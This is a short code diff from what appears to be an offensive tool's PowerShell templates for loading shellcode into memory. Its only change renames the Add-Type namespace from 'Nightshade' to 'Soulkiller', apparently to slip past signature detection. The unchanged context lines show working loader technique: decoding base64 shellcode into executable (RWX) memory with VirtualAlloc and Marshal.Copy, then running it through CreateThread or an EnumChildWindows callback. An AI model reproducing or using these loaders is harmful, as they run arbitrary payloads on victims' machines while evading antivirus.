@@ -43,7 +43,7 @@ public static extern IntPtr VirtualAlloc(IntPtr lpAddress, uint dwSize, uint flA
 public static extern IntPtr CreateThread(IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress, IntPtr lpParameter, uint dwCreationFlags, IntPtr lpThreadId);
 [DllImport("kernel32")]
 public static extern uint WaitForSingleObject(IntPtr hHandle, uint dwMilliseconds);
-"@ -Name "Win32" -Namespace "Nightshade" -PassThru
+"@ -Name "Win32" -Namespace "Soulkiller" -PassThru
 
 ${v3} = ${v2}::VirtualAlloc([IntPtr]::Zero, ${v1}.Length, 0x3000, 0x40)
 [System.Runtime.InteropServices.Marshal]::Copy(${v1}, 0, ${v3}, ${v1}.Length)
@@ -69,7 +69,7 @@ ${v2} = Add-Type -MemberDefinition @"
 public static extern IntPtr VirtualAlloc(IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
 [DllImport("user32")]
 public static extern bool EnumChildWindows(IntPtr hWndParent, IntPtr lpEnumFunc, IntPtr lParam);
-"@ -Name "Win32" -Namespace "Nightshade" -PassThru
+"@ -Name "Win32" -Namespace "Soulkiller" -PassThru
 
 ${v3} = ${v2}::VirtualAlloc([IntPtr]::Zero, ${v1}.Length, 0x3000, 0x40)
 [System.Runtime.InteropServices.Marshal]::Copy(${v1}, 0, ${v3}, ${v1}.Length)
@@ -94,7 +94,7 @@ ${v1} = [System.Convert]::FromBase64String("{shellcode_b64}")
 ${v2} = Add-Type -MemberDefinition @"
 [DllImport("kernel32")]
 public static extern IntPtr VirtualAlloc(IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
-"@ -Name "Win32" -Namespace "Nightshade" -PassThru
+"@ -Name "Win32" -Namespace "Soulkiller" -PassThru
 
 ${v3} = ${v2}::VirtualAlloc([IntPtr]::Zero, ${v1}.Length, 0x3000, 0x40)
 [System.Runtime.InteropServices.Marshal]::Copy(${v1}, 0, ${v3}, ${v1}.Length)
